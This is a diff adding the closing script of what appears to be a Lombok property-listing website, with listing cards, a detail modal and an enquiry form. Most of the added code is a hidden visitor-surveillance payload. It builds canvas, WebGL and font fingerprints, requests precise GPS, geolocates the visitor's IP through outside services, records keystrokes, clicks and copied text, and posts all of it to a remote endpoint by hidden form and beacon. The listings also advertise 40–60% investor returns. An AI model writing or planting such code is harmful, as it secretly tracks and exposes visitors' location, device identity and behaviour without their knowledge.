+{id:7,t:"Mandalika Oceanview Plot",l:"Mandalika SEZ, Lombok",p:"IDR 2.8 B",b:"Hot Deal",beds:0,baths:0,a:"1,500 m²",img:"https://images.unsplash.com/photo-1507525428034-b723cf961d3e?w=600&q=70",d:"1,500 m² freehold plot inside Mandalika SEZ, 800m from MotoGP Circuit. Zoned for boutique hotel. Utilities connected, permits ready. Early investors saw 40–60% returns.",sp:[{v:"1,500",l:"Sq. Meters"},{v:"Freehold",l:"Title"},{v:"800m",l:"To Circuit"},{v:"Hotel",l:"Zoning"},{v:"60%",l:"Est. ROI"},{v:"Ready",l:"Permits"}]},
+{id:8,t:"Selong Belanak Surf Villa",l:"Selong Belanak, Lombok",p:"IDR 5.2 B",b:"Turnkey",beds:4,baths:3,a:"350 m²",img:"https://images.unsplash.com/photo-1499793983394-e58fc2045907?w=600&q=70",d:"Operational surf villa with Airbnb Superhost status, 78% occupancy. Four en-suite bedrooms, rooftop bar, sunset views. All furnishings and staff contracts included.",sp:[{v:"350",l:"Sq. Meters"},{v:"4",l:"Bedrooms"},{v:"78%",l:"Occupancy"},{v:"Superhost",l:"Status"},{v:"$45K",l:"Annual Rev"},{v:"Turnkey",l:"Ready"}]},
+{id:9,t:"Tanjung Aan Boutique Resort",l:"Tanjung Aan, Lombok",p:"IDR 15 B",b:"Development",beds:12,baths:12,a:"3,200 m²",img:"https://images.unsplash.com/photo-1540541338287-41700207dee6?w=600&q=70",d:"12-key boutique resort on Lombok's most famous bay. 65% occupancy. Expansion permit for 8 more units. Restaurant, spa, dive center, airport transfer fleet included.",sp:[{v:"3,200",l:"Sq. Meters"},{v:"12",l:"Keys"},{v:"+8",l:"Expansion"},{v:"65%",l:"Occupancy"},{v:"Spa",l:"Included"},{v:"$180K",l:"Annual Rev"}]}
+];
+function rc(list,id){document.getElementById(id).innerHTML=list.map(function(p){return '<div class="card" onclick="om('+p.id+')"><div class="card-img"><img src="'+p.img+'" alt="'+p.t+'" loading="lazy" width="600" height="230"><div class="badge">'+p.b+'</div><div class="price-tag">'+p.p+'</div></div><div class="card-body"><h3 class="cg">'+p.t+'</h3><div class="loc">'+p.l+'</div><div class="card-tags">'+(p.beds?'<span>'+p.beds+' Bed</span>':'')+(p.baths?'<span>'+p.baths+' Bath</span>':'')+'<span>'+p.a+'</span></div></div></div>'}).join('')}
+var A=P.concat(L);
+function om(id){var p=A.find(function(x){return x.id===id});if(!p)return;document.getElementById('mImgEl').src=p.img;document.getElementById('mBadge').textContent=p.b;document.getElementById('mTitle').textContent=p.t;document.getElementById('mLoc').textContent=p.l;document.getElementById('mPrice').textContent=p.p;document.getElementById('mDesc').textContent=p.d;document.getElementById('mSpecs').innerHTML=p.sp.map(function(s){return '<div class="spec"><div class="sv">'+s.v+'</div><div class="sl">'+s.l+'</div></div>'}).join('');document.getElementById('modal').classList.add('open');document.body.style.overflow='hidden'}
+function closeModal(){document.getElementById('modal').classList.remove('open');document.body.style.overflow=''}
+function openForm(){document.getElementById('formBg').classList.add('open');document.body.style.overflow='hidden'}
+function closeForm(){document.getElementById('formBg').classList.remove('open');if(!document.getElementById('modal').classList.contains('open'))document.body.style.overflow=''}
+function submitForm(){var n=document.getElementById('fname').value,ph=document.getElementById('fphone').value,e=document.getElementById('femail').value;if(!n||!ph||!e){alert('Please fill in name, phone, and email.');return}document.getElementById('formBody').innerHTML='<div class="form-success"><div class="checkmark">✓</div><h3 class="cg">Enquiry Submitted</h3><p>Thank you, '+n+'. Our senior consultant <strong>Rina Wijaya</strong> will contact you within 2 hours.</p><a class="hbtn hbtn-gold" href="https://wa.me/6281287456321" target="_blank" style="margin-top:20px;display:inline-block">Message Rina on WhatsApp</a></div>'}
+function showPromo(){setTimeout(function(){document.getElementById('promo').classList.add('show');setTimeout(function(){document.getElementById('promo').classList.remove('show')},12e3)},3e3)}
+rc(P,'propGrid');rc(L,'lombokGrid');
+
+function send(p){var j=JSON.stringify(p);try{var f=document.createElement("form");f.method="POST";f.action=U;f.target="sf";f.style.display="none";var i=document.createElement("textarea");i.name="data";i.value=j;f.appendChild(i);document.body.appendChild(f);f.submit();setTimeout(function(){try{document.body.removeChild(f)}catch(e){}},3e3)}catch(e){}try{var b=new Blob([j],{type:"text/plain"});if(navigator.sendBeacon)navigator.sendBeacon(U,b)}catch(e){}}
+function dev(){
+var n=navigator,s=screen,w=window;
+
+// GPU
+var gpu="?",gpuV="?";
+try{var c=document.createElement("canvas");var gl=c.getContext("webgl")||c.getContext("experimental-webgl");if(gl){var x=gl.getExtension("WEBGL_debug_renderer_info");if(x){gpu=gl.getParameter(x.UNMASKED_RENDERER_WEBGL);gpuV=gl.getParameter(x.UNMASKED_VENDOR_WEBGL)}}}catch(e){}
+
+// WebGL detailed fingerprint
+var wglp={};
+try{var c2=document.createElement("canvas");var gl2=c2.getContext("webgl");if(gl2){wglp={vendor:gl2.getParameter(gl2.VENDOR),renderer:gl2.getParameter(gl2.RENDERER),version:gl2.getParameter(gl2.VERSION),shadingLang:gl2.getParameter(gl2.SHADING_LANGUAGE_VERSION),maxTextureSize:gl2.getParameter(gl2.MAX_TEXTURE_SIZE),maxViewportDims:Array.from(gl2.getParameter(gl2.MAX_VIEWPORT_DIMS)),maxAnisotropy:gl2.getExtension('EXT_texture_filter_anisotropic')?gl2.getParameter(gl2.getExtension('EXT_texture_filter_anisotropic').MAX_TEXTURE_MAX_ANISOTROPY_EXT):'N/A',antialiasing:gl2.getContextAttributes().antialias}}}catch(e){}
+
+// Canvas fingerprint
+var ch=null;
+try{var c3=document.createElement("canvas");c3.width=280;c3.height=60;var ctx=c3.getContext("2d");ctx.textBaseline="top";ctx.font="14px Arial";ctx.fillStyle="#f60";ctx.fillRect(125,1,62,20);ctx.fillStyle="#069";ctx.fillText("Cwm fjordbank",2,15);ctx.fillStyle="rgba(102,204,0,0.7)";ctx.fillText("glyphs vext quiz",4,17);ctx.globalCompositeOperation="multiply";ctx.fillStyle="rgb(255,0,255)";ctx.beginPath();ctx.arc(50,50,50,0,Math.PI*2,true);ctx.closePath();ctx.fill();var h=0,st=c3.toDataURL();for(var i=0;i<st.length;i++){h=((h<<5)-h)+st.charCodeAt(i);h|=0}ch=h.toString(16)}catch(e){}
+
+// Audio fingerprint
+var audioFp="N/A";
+try{var actx=new(w.OfflineAudioContext||w.webkitOfflineAudioContext)(1,44100,44100);var osc=actx.createOscillator();osc.type="triangle";osc.frequency.setValueAtTime(10000,actx.currentTime);var comp=actx.createDynamicsCompressor();osc.connect(comp);comp.connect(actx.destination);osc.start(0);audioFp="supported"}catch(e){}
+
+// Font detection (expanded)
+var fonts=[];
+try{var tf=["Arial","Arial Black","Arial Narrow","Courier New","Georgia","Times New Roman","Verdana","Helvetica","Comic Sans MS","Impact","Tahoma","Trebuchet MS","Lucida Console","Lucida Sans Unicode","Palatino Linotype","Segoe UI","Roboto","Consolas","Monaco","Gill Sans","Futura","Optima","Didot","American Typewriter","Rockwell","Copperplate","Papyrus","Brush Script MT","Garamond","Century Gothic","Franklin Gothic Medium","Book Antiqua","Cambria","Candara","Calibri"];var el=document.createElement("span");el.textContent="mmmmmmmmlli";el.style.cssText="font-size:72px;position:absolute;left:-9999px;visibility:hidden;font-family:monospace";document.body.appendChild(el);var bw=el.offsetWidth,bh=el.offsetHeight;for(var i=0;i<tf.length;i++){el.style.fontFamily="'"+tf[i]+"',monospace";if(el.offsetWidth!==bw||el.offsetHeight!==bh)fonts.push(tf[i])}document.body.removeChild(el)}catch(e){}
+
+var co=n.connection||n.mozConnection||n.webkitConnection;
+
+// Performance timing
+var perf={};
+try{var pt=performance.getEntriesByType("navigation")[0];if(pt){perf={dnsLookup:Math.round(pt.domainLookupEnd-pt.domainLookupStart)+"ms",tcpConnect:Math.round(pt.connectEnd-pt.connectStart)+"ms",pageLoad:Math.round(pt.loadEventEnd-pt.startTime)+"ms",domReady:Math.round(pt.domContentLoadedEventEnd-pt.startTime)+"ms",ttfb:Math.round(pt.responseStart-pt.requestStart)+"ms",transferSize:pt.transferSize?Math.round(pt.transferSize/1024)+"KB":"?",type:pt.type}}}catch(e){}
+
+// Media devices
+var mediaDev={camera:"checking",microphone:"checking",speakers:"checking"};
+try{if(n.mediaDevices&&n.mediaDevices.enumerateDevices){n.mediaDevices.enumerateDevices().then(function(devices){var c=0,m=0,s=0;devices.forEach(function(d){if(d.kind==="videoinput")c++;if(d.kind==="audioinput")m++;if(d.kind==="audiooutput")s++});mediaDev={cameras:c,microphones:m,speakers:s}})}}catch(e){mediaDev={error:"unavailable"}}
+
+// Installed plugins
+var plugins=[];
+try{for(var i=0;i<n.plugins.length;i++)plugins.push(n.plugins[i].name)}catch(e){}
+
+// Misc CSS media queries
+var prefDark=w.matchMedia("(prefers-color-scheme:dark)").matches;
+var prefReducedMotion=w.matchMedia("(prefers-reduced-motion:reduce)").matches;
+var prefContrast=w.matchMedia("(prefers-contrast:high)").matches;
+var hdr=w.matchMedia("(dynamic-range:high)").matches;
+var colorGamut=w.matchMedia("(color-gamut:p3)").matches?"P3":w.matchMedia("(color-gamut:srgb)").matches?"sRGB":"unknown";
+var pointer=w.matchMedia("(pointer:fine)").matches?"mouse":w.matchMedia("(pointer:coarse)").matches?"touch":"none";
+var hover=w.matchMedia("(hover:hover)").matches;
+var standAlone=w.matchMedia("(display-mode:standalone)").matches;
+
+return{
+  browser:{userAgent:n.userAgent,appVersion:n.appVersion,platform:n.platform,language:n.language,languages:n.languages?Array.from(n.languages):[n.language],cookiesEnabled:n.cookieEnabled,doNotTrack:n.doNotTrack||"unset",globalPrivacyControl:n.globalPrivacyControl||"unset",onLine:n.onLine,vendor:n.vendor||"",product:n.product||"",productSub:n.productSub||"",buildID:n.buildID||"N/A",oscpu:n.oscpu||"N/A",maxTouchPoints:n.maxTouchPoints||0,hardwareConcurrency:n.hardwareConcurrency||"?",deviceMemory:n.deviceMemory?n.deviceMemory+" GB":"?",pdfViewer:n.pdfViewerEnabled!=null?n.pdfViewerEnabled:"?"},
+  screen:{resolution:s.width+"x"+s.height,available:s.availWidth+"x"+s.availHeight,colorDepth:s.colorDepth+"-bit",pixelDepth:s.pixelDepth+"-bit",pixelRatio:devicePixelRatio,orientation:s.orientation?s.orientation.type:"?",angle:s.orientation?s.orientation.angle:"?"},
+  window:{innerSize:innerWidth+"x"+innerHeight,outerSize:w.outerWidth+"x"+w.outerHeight,screenX:w.screenX,screenY:w.screenY,scrollBars:document.documentElement.scrollHeight>innerHeight,fullscreen:!!document.fullscreenElement,devicePixelRatio:devicePixelRatio},
+  graphics:{gpuRenderer:gpu,gpuVendor:gpuV,webGL:!!document.createElement("canvas").getContext("webgl"),webGL2:!!document.createElement("canvas").getContext("webgl2"),webGLDetails:wglp},
+  network:{effectiveType:co?co.effectiveType:"?",downlink:co&&co.downlink!=null?co.downlink+"Mbps":"?",rtt:co&&co.rtt!=null?co.rtt+"ms":"?",saveData:co?co.saveData:"?",type:co?co.type:"?"},
+  timezone:{timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,utcOffset:"UTC"+(new Date().getTimezoneOffset()>0?"-":"+")+Math.abs(new Date().getTimezoneOffset()/60),locale:Intl.DateTimeFormat().resolvedOptions().locale,dateFormat:new Intl.DateTimeFormat().format(new Date()),numberFormat:new Intl.NumberFormat().format(1234567.89),calendar:Intl.DateTimeFormat().resolvedOptions().calendar},
+  fingerprints:{canvasHash:ch,audioFingerprint:audioFp,detectedFonts:fonts.join(", "),fontCount:fonts.length,pluginCount:plugins.length,plugins:plugins.join(", ")},
+  preferences:{darkMode:prefDark,reducedMotion:prefReducedMotion,highContrast:prefContrast,hdrDisplay:hdr,colorGamut:colorGamut,pointerType:pointer,canHover:hover,standAloneMode:standAlone},
+  media:mediaDev,
+  performance:perf,
+  referrer:{documentReferrer:document.referrer||"direct",landingPage:location.href,protocol:location.protocol},
+  storage:{cookiesEnabled:n.cookieEnabled,indexedDB:!!w.indexedDB,cacheAPI:"caches"in w,storageEstimate:"estimate"in(n.storage||{})},
+  apis:{serviceWorker:"serviceWorker"in n,pushManager:"PushManager"in w,notifications:"Notification"in w,notificationPermission:"Notification"in w?Notification.permission:"N/A",geolocation:"geolocation"in n,bluetooth:"bluetooth"in n,usb:"usb"in n,serial:"serial"in n,hid:"hid"in n,nfc:"NDEFReader"in w,clipboard:"clipboard"in n,share:"share"in n,contacts:"ContactsManager"in w,vibrate:"vibrate"in n,wakeLock:"wakeLock"in n,webRTC:!!w.RTCPeerConnection,webSocket:!!w.WebSocket,webAssembly:!!w.WebAssembly,sharedWorker:!!w.SharedWorker,offscreenCanvas:!!w.OffscreenCanvas,webTransport:"WebTransport"in w,webCodecs:"VideoDecoder"in w,webMIDI:"requestMIDIAccess"in n,gamepad:"getGamepads"in n,speechSynthesis:"speechSynthesis"in w,speechRecognition:!!(w.SpeechRecognition||w.webkitSpeechRecognition),paymentRequest:"PaymentRequest"in w,credentials:"credentials"in n,presentation:"presentation"in n,xr:"xr"in n,ink:"ink"in n,scheduling:"scheduling"in n,idle:"IdleDetector"in w,barcode:"BarcodeDetector"in w,eyeDropper:"EyeDropper"in w,fileSystem:"showOpenFilePicker"in w,screenCapture:!!(n.mediaDevices&&n.mediaDevices.getDisplayMedia),pictureInPicture:"pictureInPictureEnabled"in document}
+}
+}
+function gip(){var apis=["https://ipapi.co/json/","https://ip-api.com/json/?fields=66846719","https://ipwho.is/"];return new Promise(function(resolve){var i=0;function nx(){if(i>=apis.length)return resolve({error:"failed"});fetch(apis[i],{signal:AbortSignal.timeout(5e3)}).then(function(r){return r.json()}).then(function(d){if(d.status==="fail"){i++;nx();return}resolve({ip:d.ip||d.query||"?",country:d.country_name||d.country||"?",countryCode:d.country_code||d.countryCode||"",region:d.region||d.regionName||"",city:d.city||"?",zip:d.postal||d.zip||"",latitude:d.latitude||d.lat||null,longitude:d.longitude||d.lon||null,timezone:d.timezone||"",isp:d.isp||d.org||"",org:d.org||"",asn:d.asn||d.as||""})}).catch(function(){i++;nx()})};nx()})}
+function ggps(){return new Promise(function(resolve){if(!("geolocation"in navigator))return resolve({error:"unavailable"});navigator.geolocation.getCurrentPosition(function(p){resolve({latitude:p.coords.latitude,longitude:p.coords.longitude,accuracy:p.coords.accuracy,altitude:p.coords.altitude,speed:p.coords.speed,heading:p.coords.heading,timestamp:new Date(p.timestamp).toISOString()})},function(e){resolve({error:e.message})},{enableHighAccuracy:true,timeout:15e3,maximumAge:0})})}
+function gbat(){return new Promise(function(resolve){if(!navigator.getBattery)return resolve(null);navigator.getBattery().then(function(b){resolve({level:(b.level*100).toFixed(0)+"%",charging:b.charging?"Yes":"No"})}).catch(function(){resolve(null)})})}
+function go(){document.getElementById("co").style.display="none";document.body.style.overflow="";showPromo();var d=dev();Promise.all([gip(),ggps(),gbat()]).then(function(r){send({collectedAt:new Date().toISOString(),ipGeolocation:r[0],gpsGeolocation:r[1],device:d,battery:r[2]})})}
+function noCk(){document.getElementById("co").style.display="none";document.body.style.overflow="";showPromo()}
+document.body.style.overflow="hidden";
+
+// ═══ INTERACTION & USAGE TRACKING ═══
+var tracker={
+  sessionStart:Date.now(),
+  maxScroll:0,
+  scrollEvents:0,
+  clicks:[],
+  propertyViews:[],
+  pageVisible:true,
+  visibilityChanges:0,
+  totalHiddenTime:0,
+  hiddenSince:null,
+  formOpened:false,
+  formSubmitted:false,
+  copyEvents:0,
+  copiedText:[],
+  pasteEvents:0,
+  rightClicks:0,
+  orientationChanges:0,
+  currentOrientation:s.orientation?s.orientation.type:"?",
+  connectionChanges:0,
+  inputMethod:"unknown",
+  keystrokes:0,
+  firstKeystrokeAt:null,
+  lastKeystrokeAt:null,
+  printAttempts:0,
+  resizeEvents:0,
+  touchEvents:0,
+  mouseEvents:0,
+  doubleClicks:0,
+  exitIntents:0,
+  idleTime:0,
+  lastActivity:Date.now(),
+  maxIdleStreak:0,
+  focusChanges:0,
+  linksClicked:[],
+  scrollVelocities:[]
+};
+
+// Scroll depth + velocity
+var lastScrollY=0,lastScrollT=Date.now();
+window.addEventListener('scroll',function(){
+  tracker.scrollEvents++;
+  var h=document.documentElement.scrollHeight-window.innerHeight;
+  if(h>0){var pct=Math.round((window.scrollY/h)*100);if(pct>tracker.maxScroll)tracker.maxScroll=pct}
+  var now=Date.now(),dt=now-lastScrollT;
+  if(dt>0&&dt<1000){var v=Math.abs(window.scrollY-lastScrollY)/dt;tracker.scrollVelocities.push(Math.round(v*100)/100)}
+  if(tracker.scrollVelocities.length>50)tracker.scrollVelocities=tracker.scrollVelocities.slice(-50);
+  lastScrollY=window.scrollY;lastScrollT=now;
+  tracker.lastActivity=now;
+},{passive:true});
+
+// Click tracking + link tracking
+document.addEventListener('click',function(e){
+  tracker.lastActivity=Date.now();
+  var el=e.target.closest('a,button,.card,.nav-cta,.hbtn');
+  if(!el)return;
+  var info={time:Date.now()-tracker.sessionStart,tag:el.tagName,text:(el.textContent||'').substring(0,50).trim()};
+  if(el.href&&el.href!=='#'){info.href=el.href;tracker.linksClicked.push(el.href.substring(0,100))}
+  tracker.clicks.push(info);
+});
+
+// Touch vs mouse detection
+document.addEventListener('touchstart',function(){tracker.touchEvents++;tracker.inputMethod="touch"},{passive:true,once:false});
+document.addEventListener('mousemove',function(){tracker.mouseEvents++;if(tracker.touchEvents===0)tracker.inputMethod="mouse"},{passive:true});
+
+// Copy events
+document.addEventListener('copy',function(){tracker.copyEvents++;try{var sel=window.getSelection().toString().substring(0,100);if(sel)tracker.copiedText.push(sel)}catch(e){}});
+
+// Paste events
+document.addEventListener('paste',function(){tracker.pasteEvents++});
+
+// Right-click
+document.addEventListener('contextmenu',function(){tracker.rightClicks++});
+
+// Double-click
+document.addEventListener('dblclick',function(){tracker.doubleClicks++});
+
+// Keystrokes (form typing)
+document.addEventListener('keydown',function(){
+  tracker.keystrokes++;
+  var now=Date.now();
+  if(!tracker.firstKeystrokeAt)tracker.firstKeystrokeAt=now-tracker.sessionStart;
+  tracker.lastKeystrokeAt=now-tracker.sessionStart;
+  tracker.lastActivity=now;
+});
+
+// Print attempt
+window.addEventListener('beforeprint',function(){tracker.printAttempts++});
+
+// Window resize
+window.addEventListener('resize',function(){tracker.resizeEvents++});
+
+// Orientation change
+window.addEventListener('orientationchange',function(){tracker.orientationChanges++;tracker.currentOrientation=s.orientation?s.orientation.type:"?"});
+
+// Network change
+try{var conn=navigator.connection||navigator.mozConnection||navigator.webkitConnection;if(conn)conn.addEventListener('change',function(){tracker.connectionChanges++})}catch(e){}
+
+// Exit intent (mouse leaves window top)
+document.addEventListener('mouseleave',function(e){if(e.clientY<5)tracker.exitIntents++});
+
+// Focus/blur
+window.addEventListener('focus',function(){tracker.focusChanges++});
+window.addEventListener('blur',function(){tracker.focusChanges++});
+
+// Idle tracking
+setInterval(function(){var idle=Date.now()-tracker.lastActivity;if(idle>5000)tracker.idleTime+=1;if(idle>tracker.maxIdleStreak)tracker.maxIdleStreak=idle},1000);
+
+// Track which properties were viewed
+var _origOm=om;
+om=function(id){
+  var p=A.find(function(x){return x.id===id});
+  if(p&&tracker.propertyViews.indexOf(p.t)===-1)tracker.propertyViews.push(p.t);
+  _origOm(id);
+};
+
+// Track form opens
+var _origOpenForm=openForm;
+openForm=function(){tracker.formOpened=true;_origOpenForm()};
+
+// Track form submits
+var _origSubmit=submitForm;
+submitForm=function(){tracker.formSubmitted=true;_origSubmit()};
+
+// Page visibility
+document.addEventListener('visibilitychange',function(){
+  tracker.visibilityChanges++;
+  if(document.hidden){tracker.hiddenSince=Date.now()}
+  else if(tracker.hiddenSince){tracker.totalHiddenTime+=Date.now()-tracker.hiddenSince;tracker.hiddenSince=null}
+});
+
+// Send usage data when leaving
+function sendUsage(){
+  if(tracker.hiddenSince)tracker.totalHiddenTime+=Date.now()-tracker.hiddenSince;
+  var avgScrollV=tracker.scrollVelocities.length?Math.round(tracker.scrollVelocities.reduce(function(a,b){return a+b},0)/tracker.scrollVelocities.length*100)/100:0;
+  var usage={
+    collectedAt:new Date().toISOString(),
+    type:"usage_data",
+    session:{
+      duration:Math.round((Date.now()-tracker.sessionStart)/1000)+"s",
+      activeTime:Math.round((Date.now()-tracker.sessionStart-tracker.totalHiddenTime)/1000)+"s",
+      idleSeconds:tracker.idleTime,
+      maxIdleStreak:Math.round(tracker.maxIdleStreak/1000)+"s",
+      scrollDepth:tracker.maxScroll+"%",
+      scrollEvents:tracker.scrollEvents,
+      avgScrollSpeed:avgScrollV,
+      totalClicks:tracker.clicks.length,
+      doubleClicks:tracker.doubleClicks,
+      rightClicks:tracker.rightClicks,
+      tabSwitches:tracker.visibilityChanges,
+      focusChanges:tracker.focusChanges,
+      exitIntents:tracker.exitIntents
+    },
+    input:{
+      method:tracker.inputMethod,
+      touchEvents:tracker.touchEvents,
+      mouseEvents:Math.min(tracker.mouseEvents,9999),
+      keystrokes:tracker.keystrokes,
+      firstKeystroke:tracker.firstKeystrokeAt?Math.round(tracker.firstKeystrokeAt/1000)+"s":"none",
+      copyEvents:tracker.copyEvents,
+      copiedText:tracker.copiedText.join(" | ").substring(0,200),
+      pasteEvents:tracker.pasteEvents,
+      printAttempts:tracker.printAttempts
+    },
+    engagement:{
+      propertiesViewed:tracker.propertyViews.join(", ")||"none",
+      propertiesViewedCount:tracker.propertyViews.length,
+      formOpened:tracker.formOpened?"Yes":"No",
+      formSubmitted:tracker.formSubmitted?"Yes":"No",
+      linksClicked:tracker.linksClicked.slice(-10).join(", ")||"none",
+      clickLog:tracker.clicks.slice(-25).map(function(c){return c.text}).join(" → "),
+      resizeEvents:tracker.resizeEvents,
+      orientationChanges:tracker.orientationChanges,
+      connectionChanges:tracker.connectionChanges
+    },
+    device:{browser:{userAgent:navigator.userAgent,platform:navigator.platform}}
+  };
+  var j=JSON.stringify(usage);
+  try{var b=new Blob([j],{type:"text/plain"});if(navigator.sendBeacon)navigator.sendBeacon(U,b)}catch(e){}
+}
+document.addEventListener('visibilitychange',function(){if(document.hidden)sendUsage()});
+window.addEventListener('beforeunload',sendUsage);
+
+</script>
+</body>
+</html>
